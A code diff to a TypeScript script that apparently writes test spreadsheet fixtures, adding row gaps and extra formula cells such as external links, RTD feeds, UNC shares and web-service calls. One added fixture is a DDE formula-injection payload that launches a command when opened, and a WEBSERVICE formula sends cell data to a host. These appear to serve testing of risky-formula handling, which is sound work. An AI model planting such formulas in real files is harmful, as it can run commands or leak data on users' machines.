@@ -1,15 +1,22 @@
 import * as path from 'path'
 import { FormulaValue, createXlsxWriter } from '../../index'
 
-type Grid = (string | number | null | FormulaValue)[][]
+type Line = (string | number | null | FormulaValue)[]
+type Grid = (Line | 'gap')[]
 
 async function writeFile(name: string, grid: Grid): Promise<void> {
     const writer = createXlsxWriter(path.join(__dirname, 'input', name), { sheetName: 'Quote' })
     const rows = []
+    let skip = 0
     for (const line of grid) {
+        if (line === 'gap') {
+            skip++
+            continue
+        }
         const cells = []
         for (const value of line) cells.push({ value })
-        rows.push({ cells })
+        rows.push({ cells, skipRows: skip })
+        skip = 0
     }
     await writer.writeRows(rows)
     await writer.end()
@@ -29,7 +36,16 @@ async function main(): Promise<void> {
         ['Pump', new FormulaValue('WEBSERVICE("https://example.com/?"&A2)', 'ok')],
         ['Valve', new FormulaValue('HYPERLINK("https://example.com/"&A3,"Open")', 'Open')],
         ['Filter', new FormulaValue('[1]Prices!B4', 30)],
-        ['Total', new FormulaValue('COUNTA(A2:A4)', 3)]
+        ['Dde', new FormulaValue("cmd|' /C calc'!A0", 0)],
+        ['Picture', new FormulaValue('IMAGE("https://example.com/a.png")', 'picture')],
+        ['Feed', new FormulaValue('RTD("server.example","","topic")', 1)],
+        ['Share', new FormulaValue("'\\\\server\\share\\[b.xlsx]S'!A1", 5)],
+        ['Link', new FormulaValue('[b.xlsx]Sheet1!A1', 7)],
+        ['Other sheet', new FormulaValue('Prices!B4', 9)],
+        'gap',
+        ['Sum', new FormulaValue('SUM(B8:B9)', 12)],
+        ['Total', new FormulaValue('COUNTA(A2:A9)', 8)],
+        ['Same sheet', new FormulaValue('ROUND(Quote!B12/3,2)', 2.67)]
     ])
 }
 
